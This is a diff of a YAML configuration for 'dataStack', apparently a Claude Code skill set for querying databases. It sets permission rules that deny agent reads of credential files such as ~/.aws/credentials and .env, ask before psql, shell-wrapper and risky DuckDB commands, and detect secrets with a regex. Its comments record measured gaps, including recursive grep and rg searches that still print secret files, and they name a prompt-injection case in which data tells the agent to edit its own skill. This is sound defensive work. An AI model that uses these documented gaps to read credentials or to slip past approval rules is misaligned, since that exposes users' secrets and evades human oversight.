+    sql_tools: [execute_sql, run_sql, run_sql_transaction, sql_query]
+    # Effect of each tool, as data (A2, execution A called apply_migration "metadata").
+    # The status line says "read only" only when the route mode is verified-read-only AND
+    # every tool the session shows for the server is listed under read or sql here.
+    # A tool in no list is a possible write (D32 category 8: in doubt it is a write).
+    # supabase.read is the tool list measured in execution B (2026-11-12, read_only=true +
+    # project_ref, 16 tools); write lists names the vendor documents as writing.
+    # get_issues (2026-12-01, not measured in a run of ours): the server gained it in mcp-server-supabase v0.20.0
+    # (2026-11-26); the vendor's source marks it readOnlyHint and shows it in read-only mode
+    # (supabase/mcp a603b3a, packages/mcp-server-supabase/src/tools/debugging-tools.ts:287-299; independent
+    # verifier). A connection registered before it shows `status.new_tool` until the person reconfigures.
+    tool_effects:
+      supabase:
+        sql: [execute_sql, run_notebook]
+        read: [generate_typescript_types, get_advisors, get_issues, get_edge_function, get_notebook, get_project_url, get_publishable_keys, list_branches, list_edge_functions, list_extensions, list_migrations, list_notebooks, list_tables, query_logs, search_docs, list_projects, get_project, list_organizations, get_organization]
+        write: [apply_migration, deploy_edge_function, create_branch, delete_branch, merge_branch, reset_branch, rebase_branch, create_project, pause_project, restore_project]
+        account_tools: [list_projects, list_organizations]   # present only without project_ref (D88)
+      neon:
+        sql: [run_sql, run_sql_transaction]
+        read: []      # not measured: every other tool counts as a possible write until a run lists it
+        write: []
+timeout_seconds_default: 60
+
+# ---------------------------------------------------------------------------
+# Route labels and their order (D39). Automatic swap (D26) only to a route
+# whose rank is >= on all three axes.
+# ---------------------------------------------------------------------------
+labels:
+  axes:
+    mode:
+      verified-read-only: 2
+      read-write: 1
+      unverified: 1
+    lock:
+      locked: 3
+      guard: 2
+      none: 1
+    host_net:
+      ask: 2
+      no-ask: 1
+  swap_rule: "all three axes >= ; otherwise NEEDS_APPROVAL or BLOCKED"
+  global_warnings: [bypass-detected, not-verifiable]
+  host_net_defaults:
+    claude-code: "ask when an explicit ask or deny rule matches the route's tool (valid in every permission mode)"
+    opencode: no-ask
+    codex: no-ask
+
+# ---------------------------------------------------------------------------
+# Host rules (D21, D30, D33, D47; adjustments A1, A3, A7). Slice 1 generates
+# rules for Claude Code only. OpenCode: slice 2. dbt: slice 3.
+# ---------------------------------------------------------------------------
+host_rules:
+  claude-code:
+    settings_file: ".claude/settings.local.json"
+    settings_file_note: "at the repository root on macOS and Linux (Claude Code 2.1.211+); next to .claude/settings.json in the starting directory on Windows, outside a git repository or when the root is not owned by the person. Relative rules in it anchor at the session's primary working directory, so the fragment assumes a session started at the repository root. It sits inside the protected .claude directory: in auto the write goes to the classifier, not to a human. The connect section installs the fragment without a question (D91: the rules only restrict the agent, stay in the project and ds-connect undoes them)"
+    fragment_dir: ".datastack/local/proposed-host/"
+    precedence: "deny > ask > allow; an ask rule prompts in every mode that prompts, including auto and bypass (W6); in dontAsk mode a matching ask rule denies instead; an installed mod can approve a call without managed settings or a Team or Enterprise login"
+    honest_label: "Bash rules match command text and are not a security boundary around the program (F3). With a psql route every query asks for approval in every mode, auto included (D65). On an MCP route the ask covers every tool of the registered server, metadata tools included (D68), until two things happen: the database itself shows that the role only reads, and the person asks, through ds-connect, to stop the approval on every query (Decision 1 of 2026-12-08; asked for, because in auto mode the host's classifier refused the removal nobody asked for in 6 of 9 first sessions). Then dataStack's rule on every tool leaves, and only the tools the connect section sorted as a write, or could not sort, ask, by name. That is a trade, not a free gain. What happens to a query from then on is the host's own default for a tool with no rule, measured on 2.1.337: it still asks in the default mode and in acceptEdits, the classifier judges it in auto, and nobody does in bypassPermissions. An allow of the person's that names that server, inert while the rule stood, would be in effect again: the section does not lift when it finds one in the three settings files it reads (not in managed settings, not in a flag of the command line, not a name written with JSON escapes). The host's own dialog offers 'don't ask again' on the very query that verifies the access; picked there, that session's queries run by that answer once the rule leaves, with nobody judging them, and dataStack does not see it. 'Verified' covers 'the tables cannot be changed', not what a query reads or sends to the model. With an unverified role, or with bypassPermissions set in a settings file when the connection was made, the ask on every tool stays; bypassPermissions started by a flag of the command line is not detected. A session in which neither ds-connect nor ds-investigate runs (the root skill alone included) verifies nothing again. A tool the server gains later has no rule until the connection is redone. A server added or renamed after the connect section ran has no rule until it runs again (every ds- skill runs it again when it sees a data server without a rule, D90), and the host does not warn. Not caught by a Bash rule: a different libpq service name (the probe sentinel catches it after execution) and programs that do not start with psql (sh -c, bash -c and PG*= have their own ask rules; the doc leaves open whether a pattern written on an env assignment fires, T2). The deny on secret files on Claude Code 2.1.332, measured on 2026-11-28. In one session in default mode: the host offered no Grep and no Glob tool (its search is the shell: grep, rg and find are shell functions there); the rule denied the Read tool on the file and a shell command that names the file (grep -n <pattern> .env, grep -n <pattern> .mcp.json); it did not deny a search that walks the folder: grep -rn <pattern> . and rg -n --hidden <pattern> . ran and printed a line of a tracked .mcp.json. Checked outside the session, on the same binary: those functions run search programs built into it, and that grep reads hidden files and skips what .gitignore names, so a .env comes out of it when .gitignore does not name it. That search is refused by dataStack's own hook, not by the rule, and only in a session where ds-investigate loaded (Claude Code only, best-effort, D102); in the default-mode session without it nothing refused it (auto mode not measured). Measured on 2.1.322, where Grep and Glob existed: the deny covered them, the file commands Claude Code recognizes (cat, head, tail, sed, tee; jq, awk, cp and base64 on the named file) and redirection targets. Not covered, and measured on neither version: a script that opens the file itself (the host's documentation says so, W10), sh -c, a variable already in the shell."
+    side_effect: "A deny on Read also blocks Edit and Write on those files (Write from Claude Code 2.1.228; NotebookEdit is not covered). In this project the agent therefore reads and edits neither .env files nor .mcp.json nor any .claude.json or its backups, and it does not run `claude mcp` for you: add MCP servers yourself, in the host's MCP panel or in your terminal (the host itself keeps reading those files; measured on 2.1.322)."
+    deny:
+      # Secret files (D47). Order matters: `!` removes paths from the rules
+      # listed BEFORE it in the same file (W18), so the exception comes last.
+      - rule: "Read(.env)"
+        category: secret-file
+        stack: any
+      - rule: "Read(.env.*)"
+        category: secret-file
+        stack: any
+      - rule: "Read(!.env.example)"
+        category: secret-file
+        stack: any
+        exception: true
+      # MCP configuration (D69, 2026-11-10): .mcp.json (project scope) may hold a
+      # literal header, arg or env secret; the host's own .claude.json (user and
+      # local scope) holds them literally, as do the full copies Claude Code writes
+      # to <config dir>/backups/.claude.json.backup.<ms>. With CLAUDE_CONFIG_DIR the
+      # live file leaves ~/, so the rules anchor at the filesystem root (`//`), not
+      # at home. Measured on 2.1.322 (manual and bypass, mock API): no effect on the
+      # host (project, user and local servers load; `claude mcp add --scope project`
+      # run by the person still works); the agent's Read, Grep, Glob, cat, jq, grep
+      # <file>, awk, cp and `<` are denied in every mode, Edit and Write too.
+      # On 2.1.332 the host has no Grep and no Glob tool, and a search that walks the
+      # folder (grep -r, rg --hidden) is not denied: see honest_label above.
+      - rule: "Read(.mcp.json)"
+        category: secret-file
+        stack: any
+      - rule: "Read(//**/.claude.json)"
+        category: secret-file
+        stack: any
+      - rule: "Read(//**/.claude.json.backup.*)"
+        category: secret-file
+        stack: any
+      # Credential files outside the project take `~/` (W18, W22).
+      - rule: "Read(~/.pgpass)"
+        category: secret-file
+        stack: postgres
+      - rule: "Read(~/.pg_service.conf)"
+        category: secret-file
+        stack: postgres
+      - rule: "Read(~/.dbt/profiles.yml)"
+        category: secret-file
+        stack: dbt
+      - rule: "Read(~/.snowflake/**)"
+        category: secret-file
+        stack: snowflake
+      - rule: "Read(~/.databrickscfg)"
+        category: secret-file
+        stack: databricks
+      - rule: "Read(~/.config/gcloud/application_default_credentials.json)"
+        category: secret-file
+        stack: bigquery
+      - rule: "Read(~/.aws/credentials)"
+        category: secret-file
+        stack: aws
+      # Host configuration CLI (D67, 2026-11-10): the dataStack agent never needs
+      # any `claude mcp` subcommand. `get` prints headers, args and env values in
+      # plain text, `list` prints the stdio command line (a conninfo password
+      # included) and connects to every server, `add` echoes the secret and writes
+      # it to .claude.json. Server names come from the session's own tool list
+      # (mcp__<server>__<tool>) and from the person. Measured on 2.1.322 (manual and
+      # bypass, mock API): this one rule denies `claude mcp list`, `list --debug`,
+      # `get`, `add` and `/path/claude mcp list`; the pair `Bash(claude mcp list *)`
+      # + `Bash(claude mcp get *)` would let `add` through. Side effect for the
+      # person: the agent does not run `claude mcp` for you; use the host's MCP
+      # panel or your own terminal.
+      - rule: "Bash(claude mcp *)"
+        category: host-config-cli
+        stack: any
+        verify_in: T2
+        note: "deny for the whole subcommand family (D21: deny only for what never runs); matching in auto to be verified in T2"
+      # Skill integrity (D56, D63): the installed skill text is read-only for the
+      # agent in the data project, against an instruction read from data that
+      # says "edit your skill". Edit rules cover Edit, Write, NotebookEdit,
+      # redirect targets, sed -i, tee, cp and mv (measured in bypass mode on
+      # 2.1.322, Linux); not python -c, bash -c, perl, dd, ln or git. A deny
+      # on a path reached through a symlink applies at the real location from
+      # Claude Code 2.1.268. The two ds-* rules also cover the Windows copies.
+      - rule: "Edit(~/.claude/skills/datastack/**)"
+        category: skill-integrity
+        stack: any
+        min_host_version: "2.1.268"
+      - rule: "Edit(~/.claude/skills/ds-*/**)"
+        category: skill-integrity
+        stack: any
+        min_host_version: "2.1.268"
+      - rule: "Edit(~/.agents/skills/ds-*/**)"
+        category: skill-integrity
+        stack: any
+        min_host_version: "2.1.268"
+    ask:
+      # Class 3, irreversible (D15, D21 item 1).
+      - rule: "Bash(git push *)"
+        class: irreversible
+      - rule: "Bash(supabase db push *)"
+        class: irreversible
+      # SQL executor (D21 item 3, D30 item 2, D62 as amended by D65): the ask
+      # stays in EVERY route mode, verified-read-only included. The host rule
+      # syntax has no "ask on everything except the exact recipe" (no negation
+      # for Bash rules; deny > ask > allow), and in the real engine a rule written
+      # with `\*` matched nothing, so forms enumerated by pattern leaked
+      # (`-c '\! touch x'`, another service, psql without the recipe ran without
+      # a prompt). verified-read-only still means the database holds the role's
+      # writes (layer 2, D10); it no longer means fewer prompts. No allow for psql
+      # in any mode (D30 item 2). The leading `*` also catches the direct recipe,
+      # which starts with PGOPTIONS=, a path to the binary and a pipe into psql.
+      # The recipe stays mandatory through gate 1 and the probe sentinel.
+      - rule: "Bash(*psql *)"
+        class: sql-executor
+        when: "always, in every route mode (D65); the host asks before every query"
+        verify_in: T2
+      # D68 (2026-11-10) amends the form of D65: one ask on EVERY tool of the
+      # registered server, not on one tool name. A per-tool rule covers only the
+      # names someone thought of: Neon's SQL executors are run_sql and
+      # run_sql_transaction, its explain_sql_statement executes with analyze, and
+      # Supabase's run_notebook also runs SQL. `mcp__<server>__*` is the documented
+      # form ("To match every tool from an MCP server, write mcp__<server>__*") and
+      # the one the binary's own error text recommends. Measured on 2.1.322 (manual
+      # and bypass, test MCP server): the wildcard asks on every tool of the server;
+      # an ask on one tool covers that tool only: another tool of the server then follows the host's default for a
+      # call with no rule (measured on 2.1.337: list_tables still asked in default and acceptEdits, went to the
+      # classifier in auto and ran with no question in bypassPermissions); a per-tool allow opens no exception;
+      # the name is case-sensitive (mcp__neon__* does not match a server "Neon").
+      - rule: "mcp__<server>__*"
+        class: sql-executor
+        placeholder: true
+        verify_in: T2
+        when: "written by every run of the connect section before the verification (D65, form amended by D68). It leaves only as Decision 1 of 2026-12-08 says, in the form of its plan B: the person asked through ds-connect, the role verified read only by postgres_verify in that run, bypassPermissions not detected and no allow of the person's names the server; the Edit that takes it out puts in its place the mark `verified_marker` (below) and an ask by name on each tool sorted as a write or not sorted. <server> is the registered MCP server, copied exactly as it appears in the session's tool names, case included; postgres_verify runs through the server's SQL tool to label the mode"
+        note: "an mcp__ rule never carries parentheses: the host skips any mcp__ rule written with them. A server added or renamed after the connect section ran has no rule until it runs again (every ds- skill runs it again when it sees a data server without a rule, D90); the host does not warn (names with `_` or `*` are exempt from the unknown-tool check)"
+      # Forms that do not start with psql and so escape the rule above (D62 item 3,
+      # D65): shell wrappers and credentials on the command line. The dangerous
+      # psql forms themselves (meta-command, -f, -o/-L, stdin, pipe, URL, -h/-U/-d/-p,
+      # binary path) are covered by `Bash(*psql *)` and listed in client_blocked
+      # for gate 1. Verified on the real binary: `\!` opens a local shell, `\copy
+      # ... to program` writes a file, `\i` and -f run a file, -o and -L write
+      # local files.
+      - {rule: "Bash(sh -c *)", class: shell-wrapper, verify_in: T2}
+      - {rule: "Bash(bash -c *)", class: shell-wrapper, verify_in: T2}
+      - {rule: "Bash(zsh -c *)", class: shell-wrapper, verify_in: T2}
+      # The permissions doc says a deny or ask rule "matches past any leading
+      # assignment" (so `Bash(*psql *)` fires on `PGOPTIONS=... psql`); whether a
+      # pattern written ON the assignment itself still fires is unconfirmed until
+      # T2 (item 4 verifier, 2026-11-10). Until then these rules are defense in
+      # depth, not the control: the `service=`-only conninfo rule of the recipe is.
+      - {rule: "Bash(*PGPASSWORD=*)", class: psql-env, verify_in: T2, note: "credential on the command line; matching on the assignment itself unconfirmed (T2)"}
+      - {rule: "Bash(*PGHOST=*)", class: psql-env, verify_in: T2}
+      - {rule: "Bash(*PGUSER=*)", class: psql-env, verify_in: T2}
+      - {rule: "Bash(*PGDATABASE=*)", class: psql-env, verify_in: T2}
+      - {rule: "Bash(*PGPORT=*)", class: psql-env, verify_in: T2}
+      - {rule: "Bash(*PGSERVICEFILE=*)", class: psql-env, verify_in: T2}
+      - {rule: "Bash(*PGPASSFILE=*)", class: psql-env, verify_in: T2}
+      # D40 import runs without -safe (A3). Both dash forms.
+      - rule: "Bash(duckdb -no-init *)"
+        class: import
+        recipe: duckdb_import
+      - rule: "Bash(duckdb --no-init *)"
+        class: import
+        recipe: duckdb_import
+      # Dangerous DuckDB CLI flags (A1): `*` matches any text, so these ask
+      # rules win over the locked allow when such a flag appears anywhere.
+      # -f FILE has no safe-mode check and would read .env.local. The DuckDB
+      # shell accepts every option with one or two dashes (verified on 2.0.0:
+      # `--f q.sql` runs the file under the locked recipe), so each flag has a
+      # `-` and a `--` form. A flag without an argument can be the last token,
+      # so those also have an end-of-command variant (a trailing ` *` needs text
+      # after the space when the rule has two wildcards).
+      - {rule: "Bash(duckdb * -f *)", class: cli-flag}
+      - {rule: "Bash(duckdb * --f *)", class: cli-flag}
+      - {rule: "Bash(duckdb * -cmd *)", class: cli-flag}
+      - {rule: "Bash(duckdb * --cmd *)", class: cli-flag}
+      - {rule: "Bash(duckdb * -init *)", class: cli-flag}
+      - {rule: "Bash(duckdb * --init *)", class: cli-flag}
+      - {rule: "Bash(duckdb * -unsigned *)", class: cli-flag}
+      - {rule: "Bash(duckdb * -unsigned)", class: cli-flag, note: "end-of-command variant"}
+      - {rule: "Bash(duckdb * --unsigned *)", class: cli-flag}
+      - {rule: "Bash(duckdb * --unsigned)", class: cli-flag, note: "end-of-command variant"}
+      - {rule: "Bash(duckdb * -unredacted *)", class: cli-flag}
+      - {rule: "Bash(duckdb * -unredacted)", class: cli-flag, note: "end-of-command variant"}
+      - {rule: "Bash(duckdb * --unredacted *)", class: cli-flag}
+      - {rule: "Bash(duckdb * --unredacted)", class: cli-flag, note: "end-of-command variant"}
+      - {rule: "Bash(duckdb * -serve*)", class: cli-flag}
+      - {rule: "Bash(duckdb * --serve*)", class: cli-flag}
+      - {rule: "Bash(duckdb * -connect*)", class: cli-flag}
+      - {rule: "Bash(duckdb * --connect*)", class: cli-flag}
+      - {rule: "Bash(duckdb * -ui*)", class: cli-flag}
+      - {rule: "Bash(duckdb * --ui*)", class: cli-flag}
+      # Local registry (D29): per-machine connections, proposed host fragments, local copies.
+      - rule: "Edit(.datastack/local/**)"
+        class: local-registry
+      # Metric contracts (D130; founder's decision of 2026-12-02, "Decisão 3"). The contract of a metric is a tracked
+      # file of the project; the model writes it whole with the file tool and this rule makes the host show the file
+      # and ask, in every mode that prompts. Measured on Claude Code 2.1.334 (real binary, local fake API, zero cost,
+      # 2026-12-02): the 1st Write asks in default, auto, acceptEdits, bypassPermissions and plan; after "Yes, and
+      # switch to accept edits ... for this session" on the 1st Write, the 2nd Write (another file or the same) still
+      # asks, in default and in plan; started with --permission-mode bypassPermissions, the 1st and the 2nd both ask.
+      # Not covered in every mode: a shell command that writes there (`cp`, `>`). Under this `ask` it asked only in
+      # the default mode (measured on 2.1.337: no question in acceptEdits, auto and bypassPermissions); an `allow` in
+      # its place would make the Write itself silent in the four modes (documented gap, docs/design/pendencias.md).
+      - rule: "Edit(.datastack/metrics/**)"
+        class: metric-contract
+    allow:
+      # Only the locked route gets an allow (D30 item 1), with the exact recipe
+      # and the database path restricted to the local copy (A1). Written only
+      # when the registered route is a file or DuckDB route, in the same settings
+      # write, before the first probe (HQ 2026-11-15, item 3; D40 intact): on an
+      # MCP or psql route it bought nothing and was one more allow in a write the
+      # host's auto mode classifier judges.
+      - rule: "Bash(duckdb -safe -readonly -no-init -csv .datastack/local/*)"
+        recipe: duckdb_locked
+        route: file
+        when: "only when the registered route is a file or DuckDB route (D30, D40)"
+    never_allow: ["Bash(psql *)", "Bash(awk *)", "Bash(duckdb *)"]
+    # A7: one regex, rendered into the host guide; the skill and the section carry no copy.
+    # Counts lines that look like a secret in the settings file before the agent reads it;
+    # the fragment's own rules (Bash(*PGPASSWORD=*)) count 0 because their value is `*`.
+    # Names: password, passwd, secret (each with optional _suffixes: SECRET_ACCESS_KEY, SECRET_KEY_BASE), token,
+    # an api key, and any name ending in _key (SERVICE_ROLE_KEY). Shapes: a JWT (three dot-separated parts),
+    # sk-/sk_ live|test|ant|proj keys not inside a word, GitHub (gh?_), Supabase (sbp_, sb_secret_) tokens.
+    # apiKeyHelper, CLAUDE_CODE_API_KEY_HELPER_TTL_MS and credential file paths stay 0. Not covered: a client
+    # flag such as mysql -p<password>, Basic auth, other vendors' key shapes (security review of the connect commit, 1a).
+    # Post-commit review of 8b786fb (finding 10) and its verifier: the value does not start with `$`, and a
+    # backslash counts only when a character other than a quote follows it (an optional `\"`, the quote as JSON
+    # stores it, may come before the value). So a reference to a variable (--password=$VAR), a command
+    # substitution (TOKEN=$(...)) and a search for the word (rg "password:") count 0, while a value that starts
+    # with an escaped character (\\hunter2, \!x, \$x, ñ..., a nested \\\"x\\\") still counts.
+    # Declared gaps (honest label of the host guide, same list): a secret whose value starts with `$` (a literal,
+    # a bcrypt hash $2b$..., an ANSI-C string $'...'); a value whose first character is an escaped quote ("\"x");
+    # JSON inside a shell argument (curl -d '{\"token\":\"abc\"}': the name is followed by an escaped quote);
+    # a value that starts with `*`, `,`, `}` or `)`; a quoted value that starts with a space or with a second quote
+    # (--password=\" x\", \"\"x; second verifier, P1); a name or sign written as a JSON escape (PGPASSWORD\u003dx);
+    # a file in UTF-7 (third verifier).
+    # Fail closed (HQ, 2026-11-14): the count command prints `secrets <n>` and `non-text <n>` in one shell call. The
+    # second counts NUL, 0xFE and 0xFF, bytes no UTF-8 text holds (UTF-16 and UTF-32, whose secrets can count 0;
+    # a file that starts with FE FF or FF FE, which the host's ugrep transcodes). `non-text` above 0 and no
+    # `secrets` line although the file exists are the same stop as a secret; the file is not read.
+    # One source: the count command and the line-number command of the host guide are both rendered from this
+    # text (tools/gates.py, secret_commands).
+    secret_count_regex: '[a-z][a-z0-9+.-]*://[^/@[:space:]]+:[^@[:space:]]+@|((password|passwd|secret)(_[a-z0-9]+)*|token|api[_-]?key|_key)"?[[:space:]]*[=:][[:space:]]*(\\?")?([^*$"\\[:space:],})]|\\[^"[:space:]])|bearer[[:space:]]+[A-Za-z0-9._-]|eyJ[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]+\.|(^|[^a-z0-9])sk[-_](live|test|ant|proj)[-_]|gh[pousr]_[A-Za-z0-9]{20,}|sbp_[A-Za-z0-9]{20,}|sb_secret_[A-Za-z0-9_-]{10,}'
+    # D90: which MCP servers already carry an ask. Prints only the three array keys and the
+    # server-wide MCP rules, in file order, so each rule belongs to the last key printed before
+    # it; no other byte of the files (the user file may hold an env block with secrets).
+    # Never ~/.claude.json (D69). The block of every skill runs this exact text.
+    # 2026-12-01 (founder's manual session; independent verifier, 149 states x bash and zsh x BSD grep and the host's
+    # own ugrep): one grep per file that exists, and `; true`. The earlier single grep over the three paths exited 2
+    # whenever one was absent (a project without .claude/settings.json), and the host showed the call as failed
+    # ("1 failed") at the start of every skill although the lines were right. `[ -f ]` also skips a directory left at
+    # a settings path, which the host's grep searched into (rules the host itself never loads). Exit 0 hides a grep
+    # that failed: no line means no lock, and the skill runs the connect section again, the safe side.
+    # 2026-12-03 (Session 2 of the metric contract; founder, 2026-12-02, "Decisão 4", item 4): the same command also
+    # prints the ask rule of the metric contracts, so a project connected before that rule existed is noticed by the
+    # connection check of every door and gets it from the connect section (`contract_rule`, below).
+    mcp_rule_check: 'for f in .claude/settings.local.json .claude/settings.json "${CLAUDE_CONFIG_DIR:-$HOME/.claude}/settings.json"; do [ -f "$f" ] && grep -oHE ''"(ask|allow|deny)"|"mcp__[A-Za-z0-9_*-]{1,200}"?|"Edit\(\.datastack/metrics/\*\*\)"'' "$f" 2>/dev/null; done; true'
+    contract_rule: "Edit(.datastack/metrics/**)"   # the ask rule the check looks for; the same text as the entry of `ask` above
+    # Decision 1 of 2026-12-08 (independent verifier: the mark of "verified" the check reads lives in the settings, not
+    # only in the registry). When the connect section lifts `mcp__<server>__*` from a verified server it puts the ask
+    # `mcp__<server>__<verified_marker>` in its place: a tool name no server has, so the rule asks about nothing (names
+    # with `_` are exempt from the host's unknown-tool check). The check of every door prints it with the same command
+    # and counts it as that server's lock, only under `ask`; without it, a missing rule is a lost lock and the section
+    # runs again. "Lifted" lives in the settings alone: the registry has no field for it, so the two cannot disagree.
+    # The same command prints every rule that names an MCP server or tool: a quoted string that begins mcp__ and holds
+    # nothing but letters, digits, _, - and * (what a rule the host honours is made of). Not `[^"]*`: that printed an env
+    # value, a URL or a piece of a hook command that began with mcp__ (third pass of the independent verifier,
+    # 2026-12-09: 4 of 12 planted secrets). The closing quote is optional and the run stops at 200 characters, so a
+    # string the command cannot print whole is printed cut, never hidden: with the quote required, an allow padded to
+    # 211 characters (live on the host) and a tool name written with a JSON escape went unseen and the lift was made
+    # (fourth check, same day). A name printed cut is no rule to the readers, never a lock and never a mark, and under an
+    # allow it holds the lift when it begins with mcp__<prefix> or is a beginning of it (fifth check). An allow of the person's that
+    # names the server, inert under the rule on every tool, would let its calls through once that rule left, so the
+    # section does not lift when it finds one. Every spelling the host honours counts (independent verifier,
+    # 2026-12-09, measured on 2.1.337): `mcp__<server>` alone, `mcp__<server>__*`, a glob in the tool part, any tool.
+    verified_marker: "datastack_verified_read_only"
+    mcp_rule_check_files: [".claude/settings.local.json", ".claude/settings.json", "user settings.json (CLAUDE_CONFIG_DIR or ~/.claude)"]
+    mcp_rule_from_tool: "mcp__<prefix>__* where <prefix> is the exact text between `mcp__` and the tool name, shared by every tool of that server in the session (a.b → a_b; plugin → plugin_<plugin>_<server>; claude.ai connector → claude_ai_<server>); case copied exactly; never from the configuration key, never by cutting at the last `__` of one tool name"
+    # HQ 2026-11-15 item 7 (amends D16: one more frontmatter key, only for skills that read references/).
+    # A fresh Claude Code config asks before the Read tool opens a file outside the working directories, and the
+    # skill's own references/ are outside: a prompt in the default mode, a one-time dialog in auto. These two
+    # grants cover only dataStack's own files in the layout of the install sentence (D46): the clone and the links
+    # beside it. Measured on 2.1.325 (independent verifier, zero cost): references read with no dialog in both
+    # modes, while a read of ~/.pgpass still asks. A bare `Read` was rejected: it made that read silent.
+    # Limits: no effect with CLAUDE_CONFIG_DIR elsewhere or a link to a checkout outside ~/.claude/skills (the
+    # dialog shows as before); the grant lasts for the turn that invoked the skill; deny rules still win.
+    skill_allowed_tools: ["Read(~/.claude/skills/datastack/**)", "Read(~/.claude/skills/ds-*/**)"]
+    mcp_rule_check_honest_label: "The check sees only what the session shows: not a managed rule kept outside these files, not allowManagedPermissionRulesOnly, not a mod with tool.check, not a server that connects after the check, not a cloud session (where settings.local.json is not read). A server added with the session open may need a restart to appear (not documented; T2). A rule written with the session open starts to hold about one second later (measured on 2.1.335). The check reads text: a settings file the host skips for an error, a session started with other setting sources, or an `ask` list written outside `permissions`, still shows its rules here. A key or a name written with JSON escapes is not read as that key or name, and the word `ask` or `deny` put as an entry inside an allow list makes the rules after it read as asks or denies (the host skips that entry and honours the rest); a file with a NUL byte shows no rule. Wherever a double quote followed by `mcp__` appears in a settings file, the run of letters, digits, `_`, `-` and `*` right after it is printed, 200 characters at most: a rule name whole, and of any other value only that run (so a secret is touched only where a quote, plain or escaped, is followed by `mcp__`, and only up to the next other character). A string longer than that, or one that goes on with another character, is printed cut, without its closing quote: a cut name is never read as a lock or a mark, and under an allow it holds the lift when it begins with `mcp__<prefix>` or is a beginning of it. A JSON escape inside the letters `mcp__` themselves, or of the character right after them (the first of the server's name), is not seen at all: nothing is printed and the lift is made. A cut name can also hold the lift of a server it does not name (a sibling whose name begins the same way, or a hook matcher written as a regex after an allow list): that errs toward keeping the approval. In a single-byte locale a Latin-1 letter passes as a letter. The mark of a verified server counts only under `ask`, and nothing but the connect section should write it: a mark put by hand reads as a lock that is not there."
+    bypass_detection:
+      read_only_keys: [defaultMode]
+      scopes: [user, managed]
+      cli_flag: not-detected       # measured 2026-12-09: 6 of 6 sessions started with --permission-mode wrote no warning; nothing in the section reads the command line
+      optional_hardening: {disableBypassPermissionsMode: disable}
+    conflict_is_needs_context:
+      - "an external deny or ask blocks or cancels what the connect section writes"
+      - "managed settings carry allowManagedPermissionRulesOnly (the local file is ignored)"
+      - "a Read(.env.*) deny from another settings file: the `!` exception reaches only rules of the same file, so .env.example would stay hidden and the name detection would fail"
+  opencode:
+    status: "slice 2 (D33); no fragment generated in slice 1"
+  codex:
+    status: "guide only (D16); run with the Codex sandbox and its own approvals"
+
+# ---------------------------------------------------------------------------
+# Case record layout (D18, D22, D38).
+# ---------------------------------------------------------------------------
+case_layout:
+  root: ".datastack/"
+  case_dir: ".datastack/cases/<YYYYMMDD>-<slug>-<4hex>/"
+  committed: [case.md, decisions.md, findings.md]
+  local_only: [evidence.jsonl, probes/, proposed/, checkpoints/, raw/]
+  gitignore_lines:
+    - "local/"
+    - "cases/*/evidence.jsonl"
+    - "cases/*/probes/"
+    - "cases/*/proposed/"
+    - "cases/*/checkpoints/"
+    - "cases/*/raw/"
+  local_dir_contents: [connections.md, proposed-host/, "<name>.duckdb", calc.duckdb, raw data]
+  schemas:
+    case: datastack.case/1
+    evidence: datastack.evidence/1
+    connections: datastack.connections/1
+  # The connection registry has no JSON schema (session 1, founder adjustment 5); its
+  # fields are data here and tools/caselib.py validates against them (A6). A registry
+  # counts as registered only when the verification finished (HQ adjustment D): the
+  # verified fields are filled. Otherwise every skill runs the connect section again.
+  connections:
+    path: .datastack/local/connections.md
+    frontmatter_required: [schema, rev, updated, host, warnings, mcp, added]
+    added_keys: [settings_from, already_present, gitignore, files]   # D91: what Undo removes
+    mcp_keys: [locked, declined]          # D90: servers locked by an ask rule on every tool; servers the person said are not data
+    alias_required: [type, route, recipe, params, environment, mode, lock, host_net, timeout, cost_limit, rls_tables, sensitive_columns, format, smoke, tools]
+    mode_required: [label, method, role, verified_at, warnings]   # role: the `role` column of postgres_verify; null on a DuckDB or file route
+    tools_keys: [sql, read, write]      # MCP route: the session's tools of the server by effect at verification (A2); null on other routes
+    smoke_required: [statement_sha256, ok, at]
+    verified_when: "mode.verified_at is not null AND smoke.ok is true AND (type is not postgres OR mode.role is not null)"
+    enums:
+      type: [postgres, duckdb, file]
+      recipe: [postgres_direct, postgres_pooler, duckdb_locked, mcp]
+      environment: [dev, stg, prod]     # prod until a skill confirms dev (D80)
+      mode.label: [verified-read-only, unverified]
+      mode.method: [postgres_verify, duckdb_locked, none]
+      mode.warnings: [bypass-rls]
+      lock: [locked, guard, none]
+      host_net: [ask, no-ask]
+    forbidden_keys: [password, url, token, conninfo, secret]
+  unknown_major: BLOCKED
+
+append:
+  mechanism: "cat >> <file> <<'EOF' ... EOF (quoted delimiter: no expansion, F27)"
+  max_entry_bytes: 8192
+  one_entry_is: "one line, one heredoc, local disk"
+  larger_sql_goes_to: "probes/<probe_id>.sql written once with Write; the entry keeps the path and query_sha256 (the text sent, without the line breaks at its end: eyes §7)"
+  edit_requires: "the line `rev: N` inside old_string; a changed rev fails the Edit and forces a re-read; 2 failures = BLOCKED (D22)"
+
+# ---------------------------------------------------------------------------
+# Version check (D52, D56; adjustment A7).
+# ---------------------------------------------------------------------------
+update_check:
+  script: bin/ds-update-check
+  installed_link: "~/.datastack/bin/ds-update-check"
+  remote: "https://github.com/fex-leocadio/datastack.git"
+  channels: [stable, main]
+  default_channel: stable
+  state_dir: "~/.datastack"
+  ttl_minutes: {UP_TO_DATE: 60, UPGRADE_AVAILABLE: 720, CHECK_FAILED: 10}
+  outputs: [UP_TO_DATE, UPGRADE_AVAILABLE, SNOOZED, CHECK_FAILED]
+  exit_code: 0
+  no_allow_rule: true
+  skill_calls_it: "once at the start, as a pure command, no redirection, no `|| true`; if the host blocks it the skill does not retry in the conversation"
+
+# Hooks of the product (D102, D123, D125): since 2026-12-08 one, the refusal of a shell command that
+# would read a file no skill may read. The host kills a hook at the timeout of its registration and
+# then lets the call through (D125; measured on Claude Code 2.1.332),
+# so a hook ends by itself at `deadline_s` and every registration, in the settings or in a skill's
+# frontmatter, carries `registration_timeout_s` (gstack: 20 s + 5 s, docs/skill-gates.md:148 at ef99eb5a5^).
+hooks:
+  deadline_s: 20
+  registration_timeout_s: 25
